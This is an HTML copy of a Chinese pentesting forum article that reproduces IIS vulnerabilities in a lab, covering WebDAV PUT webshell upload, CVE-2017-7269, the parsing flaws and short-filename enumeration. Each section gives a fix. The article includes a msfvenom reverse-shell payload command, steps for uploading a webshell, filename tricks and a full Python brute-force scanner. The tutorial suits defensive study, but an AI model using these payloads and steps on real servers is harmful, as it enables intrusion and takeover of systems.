@@ -1,0 +1,429 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Web中间件常见漏洞总结——IIS篇</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Web中间件常见漏洞总结——IIS篇</h1>
+
+<div class="meta">
+
+作者：cHr1s
+
+<br>
+
+发布时间：2021-02-07 10:51:41
+
+<br>
+
+浏览：20095
+
+&nbsp;&nbsp;
+
+评论：28
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Web中间件常见漏洞总结——IIS篇</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2021-02-07 10:51:41</span>
+<span class="meta_comments"><a href="articles-59674.html#comments">28</a></span>
+                        <span class="meta_author"><a href="members-profile-13312.html" title="cHr1s" rel="author" class="article-meta-data"><i class="fa fa-user"></i>cHr1s</a></span>
+                        <span class="meta_eyes">20095</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>0x01 前言</h1>
+<p>渗透过程中会遇到各种中间件，某些中间件版本存在远程执行、任意文件上传等漏洞。本文对IIS相关漏洞进行整理，方便我们在渗透过程中快速查阅IIS漏洞。文章粗略浅显，适合刚入行的新手观看。</p>
+<h1>0x02 目录</h1>
+<p><strong>IIS6.0 PUT漏洞</strong></p>
+<p><strong>IIS6.0 远程代码执行漏洞 CVE-2017-7269</strong></p>
+<p><strong>IIS6.0 解析漏洞</strong></p>
+<p><strong>IIS7.0/7.5 解析漏洞</strong></p>
+<p><strong>IIS短文件名漏洞</strong></p>
+<blockquote>
+<p>IIS对应windows系统版本：
+Windows Server 2000 —— IIS 5.0
+Windows XP SP1 —— IIS 5.1
+Windows XP SP2，SP3 —— IIS 5.1
+Windows Server 2003，XP porfessional —— IIS 6.0
+Windows Vista Ultimate —— IIS 7.0
+Windows 7 —— IIS 7，IIS 7.5
+Windows Server 2008 SP2，SP3 —— IIS 7.0
+Windows Server 2008 R2，部分Windows 7 —— IIS 7.5
+Windows Server 2008 SP2，SP3 —— IIS 7.0
+Windows Server 2012，Windows 8 —— IIS 8.0
+Windows Server 2012 R2 —— IIS 8.5
+windows Server 2016，Windows10 —— IIS 10</p>
+</blockquote>
+<h1>0x03 IIS6.0 PUT漏洞</h1>
+<h2>漏洞原理</h2>
+<p>IIS6.0 server在web服务扩展中开启了WebDAV（Web-based Distributed Authoring and Versioning）。WebDAV是一种HTTP1.1的扩展协议。它扩展了HTTP 1.1，在GET、POST、HEAD等几个HTTP标准方法以外添加了一些新的方法，如PUT，使应用程序可对Web Server直接读写，并支持写文件锁定(Locking)及解锁(Unlock)，还可以支持文件的版本控制。可以像在操作本地文件夹一样操作服务器上的文件夹，该扩展也存在缺陷，利用PUT方法可直接向服务器上传恶意文件，控制服务器。</p>
+<h2>环境搭建</h2>
+<p>windows server 2003 安装IIS6.0：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071043ed3dd4370c289f6e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071043ed3dd4370c289f6e.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>开启WebDAV服务：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071043a407119e02b3660c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071043a407119e02b3660c.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>网站目录允许来宾用户写入：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/21020710437ad0b28c8489d86b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/21020710437ad0b28c8489d86b.jpg" class="size-full visible animated" width="366px"></a></div><p></p>
+<h2>漏洞复现</h2>
+<p>这里我们使用IISPutScanner工具进行复现。</p>
+<p>首先使用工具扫描目标地址：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071043affb0f45af5ad3c0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071043affb0f45af5ad3c0.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现存在IIS6.0 PUT漏洞，右键选择上传文件：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/21020710438858c1e80c3894d9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/21020710438858c1e80c3894d9.jpg" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/21020710436c72a474c7d5cb2e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/21020710436c72a474c7d5cb2e.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>数据包格式选择PUT，选择asp一句话木马，点击提交数据包：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071043cd70a31dedf6e595.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071043cd70a31dedf6e595.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>然后数据包格式选择MOVE，再次点击提交数据包，此时可得到webshell路径：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071043aba39941452e477b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071043aba39941452e477b.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>使用菜刀连接我们的webshell:</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/210207104348d16d3758df7d45.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/210207104348d16d3758df7d45.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>成功获得服务器权限。</p>
+<h2>修复方案</h2>
+<ul>
+<li>关闭WebDAV服务扩展 </li>
+<li>关闭IIS来宾用户写入权限</li>
+</ul>
+<h1>0x04 IIS6.0 远程代码执行漏洞 CVE-2017-7269</h1>
+<h2>漏洞原理</h2>
+<p>在Windows Server 2003的IIS6.0的WebDAV服务的ScStoragePathFromUrl函数存在缓存区溢出漏洞，攻击者通过一个以<code>"If: &lt;http://"</code>开始的较长header头的PROPFIND请求执行任意代码，控制目标主机。</p>
+<h2>环境搭建</h2>
+<p>IIS6.0开启WebDAV服务扩展：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/21020710439dba64f7d85dc463.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/21020710439dba64f7d85dc463.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>漏洞复现</h2>
+<p>使用IISPutScanner工具扫描目标地址：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/21020710452df425a137a43e71.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/21020710452df425a137a43e71.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现目标存在WebDAV远程代码执行漏洞，使用网上公开的利用工具复现漏洞：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/210207104558da98e8e06ed652.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/210207104558da98e8e06ed652.jpg" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045e94db8e31a9b48da.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045e94db8e31a9b48da.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>生成bin文件：</p>
+<pre><code>msfvenom -p windows/shell_reverse_tcp LHOST=192.168.157.133 LPORT=8077 EXITFUNC=thread PrependMigrate=true PrependMigrateProc=rundll32.exe &gt;iis</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045ff5cfc43f270d45e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045ff5cfc43f270d45e.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>反弹shell:</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045046ba033681ea67a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045046ba033681ea67a.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>此漏洞成功利用后会导致IIS服务崩溃，反弹shell提升为管理员权限后务必重启IIS服务。</p>
+<p>批量检测脚本：</p>
+<p><code>https://github.com/admintony/Windows-Exploit/tree/master/IIS6_WebDAV_Scanner</code></p>
+<h2>修复方案</h2>
+<ul>
+<li>关闭WebDAV服务扩展</li>
+</ul>
+<h1>0x05 IIS6.0 解析漏洞</h1>
+<h2>漏洞原理</h2>
+<p>基于文件名</p>
+<p>IIS6.0默认不解析<code>;</code>号后面的内容，例如<code>1.asp;.jpg</code>会当成<code>1.asp</code>解析，相当于分号截断。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045905e117fb7eed05f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045905e117fb7eed05f.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>基于文件夹</p>
+<p>IIS6.0会将<code>/*.asp/</code>文件夹下的文件当成asp解析。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045aa884df98d459639.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045aa884df98d459639.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>修复方案</h2>
+<p>由于微软并不认为这是一个漏洞，也没有推出相关的修复补丁，因此我们需要自己设置:</p>
+<ul>
+<li>取消网站目录脚本执行权限：</li>
+</ul>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045bddbc4c5fa22c9e8.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045bddbc4c5fa22c9e8.jpg" class="size-full visible animated" width="472px"></a></div><p></p>
+<ul>
+<li>禁止创建文件夹</li>
+<li>重命名上传文件为时间戳+<code>.jpg</code>或随机数+<code>.jpg</code>等</li>
+</ul>
+<h1>0x06 IIS7.0/7.5 解析漏洞</h1>
+<h2>漏洞原理</h2>
+<p>IIS7.*在FastCGI运行php的情况下，php默认配置<code>cgi.fix_pathinfo=1</code>，导致在任意文件后面添加<code>/.php</code>，服务器就会解析成php。</p>
+<h2>环境搭建</h2>
+<p>在windows server 2008 R2系统中打开服务器管理器，点击添加角色，添加web服务IIS，勾选如下选项，点击下一步并安装：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045cd916cbbfec6b387.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045cd916cbbfec6b387.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>等待片刻后，IIS7.5安装完成:</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/210207104503deaf303f2a0fa4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/210207104503deaf303f2a0fa4.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>下载php安装包php-5.3.9-Win32-VC9-x86.msi，安装php。</p>
+<blockquote>
+<p>下载地址：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwindows.php.net%2Fdownloads%2Freleases%2Farchives%2F" target="_blank">https://windows.php.net/downloads/releases/archives/</a></p>
+</blockquote>
+<p>在Web Server Setup步骤中选择<code>IIS FastCGI</code>：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045b94371d7f3710df4.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045b94371d7f3710df4.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>来到IIS7.5，点击<code>ISAPI和CGI限制</code>，添加php-cgi.exe安装路径：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045edd82e3f6b4b5d12.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045edd82e3f6b4b5d12.jpg" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/21020710455d660b7a32b6d515.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/21020710455d660b7a32b6d515.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>返回，点击<code>处理程序映射</code>，添加脚本映射，配置如下：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/21020710457b7bf0e32e3d2254.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/21020710457b7bf0e32e3d2254.jpg" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/210207104544908efb136091fb.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/210207104544908efb136091fb.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>此时环境配置完成，phpinfo测试：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045d4810163a936ddef.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045d4810163a936ddef.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>漏洞复现</h2>
+<p>访问.jpg文件：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/210207104520440776d4535908.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/210207104520440776d4535908.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用解析漏洞：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/21020710450f6189c570737861.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/21020710450f6189c570737861.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>修复方案</h2>
+<ul>
+<li>将<code>cgi.fix_pathinfo</code>设置为0并重启php-cgi程序</li>
+</ul>
+<h1>0x07 IIS短文件名漏洞</h1>
+<h2>漏洞原理</h2>
+<p>为了兼容16位MS-DOS程序，Windows为文件名较长的文件（和文件夹）生成了对应的windows 8.3 短文件名。
+使用命令<code>dir /x</code>可以看到短文件名的效果：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045081a76fff86da833.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045081a76fff86da833.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>观察执行结果可以发现，短文件名如下特征：</p>
+<ul>
+<li>只有6位显示，后续字符用<code>~1</code>代替。</li>
+<li>后缀名称只显示3位。</li>
+</ul>
+<p>我们可以对启用.net的IIS暴力猜解短文件名，原因是：
+1.访问某个存在的短文件名，返回404：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/210207104570d8f05ace45addf.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/210207104570d8f05ace45addf.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>2.访问某个不存在的短文件名，返回400:</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045e76562f40bcdd118.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045e76562f40bcdd118.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>漏洞复现</h2>
+<p>使用网上公开的利用脚本暴力猜解短文件名：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2102/2102071045cdae3b2b75dbb4bb.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2102/2102071045cdae3b2b75dbb4bb.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>脚本代码：</p>
+<pre><code class="language-python">#!/usr/bin/env python
+# encoding:utf-8
+# An IIS short_name scanner   my[at]lijiejie.com  http://www.lijiejie.com    
+
+import sys
+import httplib
+import urlparse
+import threading
+import Queue
+import time
+
+class Scanner():
+    def __init__(self, target):
+        self.target = target.lower()
+        if not self.target.startswith('http'):
+            self.target = 'http://%s' % self.target
+        self.scheme, self.netloc, self.path, params, query, fragment = \
+                     urlparse.urlparse(target)
+        if self.path[-1:] != '/':    # ends with slash
+            self.path += '/'
+        self.alphanum = 'abcdefghijklmnopqrstuvwxyz0123456789_-'
+        self.files = []
+        self.dirs = []
+        self.queue = Queue.Queue()
+        self.lock = threading.Lock()
+        self.threads = []
+        self.request_method = ''
+        self.msg_queue = Queue.Queue()
+        self.STOP_ME = False
+        threading.Thread(target=self._print).start()
+
+    def _conn(self):
+        try:
+            if self.scheme == 'https':
+                conn = httplib.HTTPSConnection(self.netloc)
+            else:
+                conn = httplib.HTTPConnection(self.netloc)
+            return conn
+        except Exception, e:
+            print '[_conn.Exception]', e
+            return None
+
+    def _get_status(self, path):
+        try:
+            conn = self._conn()
+            conn.request(self.request_method, path)
+            status = conn.getresponse().status
+            conn.close()
+            return status
+        except Exception, e:
+            raise Exception('[_get_status.Exception] %s' % str(e) )
+
+    def is_vul(self):
+        try:
+            for _method in ['GET', 'OPTIONS']:
+                self.request_method = _method
+                status_1 = self._get_status(self.path + '/*~1*/a.aspx')    # an existed file/folder
+                status_2 = self._get_status(self.path + '/l1j1e*~1*/a.aspx')    # not existed file/folder
+                if status_1 == 404 and status_2 != 404:
+                    return True
+            return  False
+        except Exception, e:
+            raise Exception('[is_vul.Exception] %s' % str(e) )
+
+    def run(self):
+        for c in self.alphanum:
+            self.queue.put( (self.path + c, '.*') )    # filename, extension
+        for i in range(20):
+            t = threading.Thread(target=self._scan_worker)
+            self.threads.append(t)
+            t.start()
+        for t in self.threads:
+            t.join()
+        self.STOP_ME = True
+
+    def report(self):
+        print '-'* 64
+        for d in self.dirs:
+            print 'Dir:  %s' % d
+        for f in self.files:
+            print 'File: %s' % f
+        print '-'*64
+        print '%d Directories, %d Files found in total' % (len(self.dirs), len(self.files))
+        print 'Note that * is a wildcard, matches any character zero or more times.'
+
+    def _print(self):
+        while not self.STOP_ME or (not self.msg_queue.empty()):
+            if self.msg_queue.empty():
+                time.sleep(0.05)
+            else:
+                print self.msg_queue.get()
+
+    def _scan_worker(self):
+        while True:
+            try:
+                url, ext = self.queue.get(timeout=1.0)
+                status = self._get_status(url + '*~1' + ext + '/1.aspx')
+                if status == 404:
+                    self.msg_queue.put('[+] %s~1%s\t[scan in progress]' % (url, ext))
+
+                    if len(url) - len(self.path)&lt; 6:    # enum first 6 chars only
+                        for c in self.alphanum:
+                            self.queue.put( (url + c, ext) )
+                    else:
+                        if ext == '.*':
+                            self.queue.put( (url, '') )
+
+                        if ext == '':
+                            self.dirs.append(url + '~1')
+                            self.msg_queue.put('[+] Directory ' +  url + '~1\t[Done]')
+
+                        elif len(ext) == 5 or (not ext.endswith('*')):    # .asp*
+                            self.files.append(url + '~1' + ext)
+                            self.msg_queue.put('[+] File ' + url + '~1' + ext + '\t[Done]')
+
+                        else:
+                            for c in 'abcdefghijklmnopqrstuvwxyz0123456789':
+                                self.queue.put( (url, ext[:-1] + c + '*') )
+                                if len(ext) &lt; 4:    # &lt; len('.as*')
+                                    self.queue.put( (url, ext[:-1] + c) )
+
+            except Queue.Empty,e:
+                break
+            except Exception, e:
+                print '[Exception]', e
+
+
+if __name__ == '__main__':
+    if len(sys.argv) == 1:
+        print 'Usage: python IIS_shortname_Scan.py http://www.target.com/'
+        sys.exit()
+
+    target = sys.argv[1]
+    s = Scanner(target)
+    if not s.is_vul():
+        s.STOP_ME = True
+        print 'Server is not vulnerable'
+        sys.exit(0)
+
+    print 'Server is vulnerable, please wait, scanning...'
+    s.run()
+    s.report()</code></pre>
+<h2>修复方案</h2>
+<ul>
+<li>升级.net framework到4.0以上版本</li>
+<li>关闭NTFS 8.3文件格式的支持（默认开启）</li>
+</ul>
+<p>1.修改注册表键值：<code>HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\FileSystem</code>，修改<code>NtfsDisable8dot3NameCreation</code>为1，并重启系统。</p>
+<p>2.windows server 2003命令行执行<code>fsutil behavior set disable8dot3 1</code>（1表示关闭，0表示开启）
+windows server 2008命令行执行<code>fsutil 8dot3name set 1</code>
+不同系统关闭命令稍有区别</p>
+<p>自评TCV:0</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13312.html"><span>cHr1s</span></a><span class="posts">57篇文章</span><span class="posts">198篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
